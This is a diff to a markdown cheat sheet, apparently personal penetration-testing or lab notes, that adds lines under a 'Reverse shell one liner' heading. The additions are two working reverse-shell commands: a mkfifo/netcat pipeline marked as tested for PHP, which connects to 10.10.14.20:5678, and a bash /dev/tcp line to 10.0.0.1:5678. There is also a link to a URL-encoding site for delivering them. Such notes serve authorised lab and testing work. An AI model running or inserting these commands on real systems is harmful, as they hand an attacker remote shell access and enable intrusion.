@@ -10,6 +10,9 @@
 
 ### Reverse shell one liner
 * http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
+* URL encode: https://www.url-encode-decode.com/
+* **(Tested - OK for PHP) `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.20 5678 >/tmp/f`**
+* `bash -i >& /dev/tcp/10.0.0.1/5678 0>&1`
 
 ### Web full shell
 Refs:
